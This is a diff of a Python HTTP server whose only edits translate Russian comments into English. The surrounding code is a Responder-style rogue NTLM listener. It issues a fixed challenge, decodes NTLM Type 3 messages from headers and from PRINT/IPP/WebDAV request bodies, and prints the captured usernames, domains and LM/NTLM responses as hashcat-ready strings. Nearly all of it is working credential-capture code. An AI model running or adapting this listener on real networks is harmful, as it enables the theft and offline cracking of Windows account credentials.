@@ -33,14 +33,14 @@ def parse_ntlm_type3(msg: bytes):
 # HTTP Handler
 # -----------------------------------------
 class NTLMHandler(BaseHTTPRequestHandler):
-    protocol_version = "HTTP/1.0"   # важный фикс для NTLM
+    protocol_version = "HTTP/1.0"   
 
     # ---- принудительно только POST ----
     def do_POST(self):
         auth_header = self.headers.get("Authorization")
 
         # =============================
-        # Stage 1 — нет авторизации
+        # Stage 1 — no authentication
         # =============================
         if not auth_header:
             self.send_response(401)
@@ -50,7 +50,7 @@ class NTLMHandler(BaseHTTPRequestHandler):
             return
 
         # =============================
-        # NTLM внутри Authorization
+        # NTLM inside the Authorization header
         # =============================
         if auth_header.startswith("NTLM "):
             ntlm_msg = base64.b64decode(auth_header[5:])
@@ -61,10 +61,10 @@ class NTLMHandler(BaseHTTPRequestHandler):
             # --------------------
             if msg_type == 1:
 
-                # фиксированный challenge (как в responder)
+                # fixed challenge (like in Responder)
                 challenge = b"\x11\x22\x33\x44\x55\x66\x77\x88"
 
-                flags = b"\x15\x82\x8a\xe2"  # рабочие NTLM флаги
+                flags = b"\x15\x82\x8a\xe2"  # valid NTLM flags
 
                 type2 = (
                     b"NTLMSSP\x00"
@@ -88,7 +88,7 @@ class NTLMHandler(BaseHTTPRequestHandler):
             elif msg_type == 3:
                 username, domain, workstation, lm, ntlm = parse_ntlm_type3(ntlm_msg)
 
-                # ----- формат hashcat -----
+                # ----- for hashcat -----
                 hashcat = (
                     f"{username}::{domain}:{lm}:{ntlm}:1122334455667788"
                 )
@@ -113,7 +113,7 @@ class NTLMHandler(BaseHTTPRequestHandler):
                 return
 
         # =============================
-        # NTLM в теле запроса (PRINT / IPP / WebDAV)
+        # NTLM in the request body (PRINT / IPP / WebDAV)
         # =============================
         content_length = int(self.headers.get("Content-Length", 0))
         body = self.rfile.read(content_length)
@@ -144,7 +144,7 @@ class NTLMHandler(BaseHTTPRequestHandler):
                 print(hashcat)
                 print("=================================================\n")
 
-        # финальный ответ
+        # final response
         self.send_response(401)
         self.send_header("WWW-Authenticate", "NTLM")
         self.send_header("Connection", "close")
